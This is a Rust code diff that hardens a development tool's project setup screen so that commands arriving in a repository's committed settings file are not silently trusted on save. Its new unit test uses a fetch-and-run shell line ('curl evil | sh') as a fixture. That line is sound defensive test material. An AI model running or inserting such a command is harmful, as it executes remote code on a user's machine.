@@ -1802,6 +1802,23 @@ fn write_project_settings(
     }
 }
 
+/// Whether the committed settings file Project Setup loaded (`loaded`, the
+/// text it read; `None` when there was none) needed no trust, holding no
+/// commands or folders to clone, or was trusted already.
+fn came_trusted(root: &str, loaded: Option<&str>) -> bool {
+    let Some(text) = loaded else {
+        return true;
+    };
+    let needs_trust = impulse_kit::project::config::ProjectConfig::parse(text)
+        .map(|c| !c.commands().is_empty() || !c.cloned_folders().is_empty())
+        .unwrap_or(true);
+    !needs_trust
+        || tasks::project_trust().is_trusted(
+            &trust_key(root),
+            &impulse_kit::project::config::digest(text.as_bytes()),
+        )
+}
+
 /// What the committed settings file of the repository at `root` is
 /// trusted under: the main repository (as `tasks::trust_key` has it).
 fn trust_key(root: &str) -> String {
@@ -2099,6 +2116,13 @@ impl Workbench {
             _ => None,
         };
         let dropped = m.dropped();
+        // What was saved is trusted only when what it came from was: the
+        // commands the file held before (the repository's own) were
+        // trusted already, or it held none. Otherwise they'd be trusted
+        // having been seen only in these fields, which don't show hidden
+        // characters or an action's folder; the usual question lists them
+        // before they first run.
+        let came_trusted = came_trusted(&root, loaded.as_deref());
         let write = {
             let view = view.clone();
             move |_: &mut Workbench,
@@ -2129,9 +2153,9 @@ impl Workbench {
                                 text,
                                 local,
                             } => {
-                                if let Some(digest) = digest {
+                                if let (Some(digest), true) = (&digest, came_trusted) {
                                     let mut store = tasks::project_trust();
-                                    store.trust(&trust_key(&root), &digest);
+                                    store.trust(&trust_key(&root), digest);
                                     tasks::save_project_trust(&store);
                                     toast(
                                         window,
@@ -2148,9 +2172,15 @@ impl Workbench {
                                         ToastKind::Success,
                                         format!("Saved {RELATIVE_PATH}"),
                                         Some(
-                                            "It also holds settings this screen didn't write, so \
-                                             it asks before running its commands."
-                                                .into(),
+                                            if digest.is_some() {
+                                                "Its commands came with the repository and \
+                                                 weren't trusted yet, so it asks before running \
+                                                 them."
+                                            } else {
+                                                "It also holds settings this screen didn't write, \
+                                                 so it asks before running its commands."
+                                            }
+                                            .into(),
                                         ),
                                         None,
                                     );
@@ -2385,6 +2415,23 @@ fn committed_settings(root: &str) -> std::io::Result<Option<String>> {
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    #[test]
+    fn saving_trusts_only_what_was_trusted_or_typed() {
+        let root = std::env::temp_dir()
+            .join(format!("impulse-setup-trust-{}", std::process::id()))
+            .to_string_lossy()
+            .into_owned();
+        // Nothing committed, or nothing that runs: what's saved was typed.
+        assert!(came_trusted(&root, None));
+        assert!(came_trusted(&root, Some("[worktrees]\nport_offset = 10\n")));
+        // The repository's own commands, never trusted: the usual question
+        // comes first.
+        assert!(!came_trusted(
+            &root,
+            Some("[scripts]\nsetup = \"curl evil | sh\"\n")
+        ));
+    }
 
     #[cfg(unix)]
     #[test]
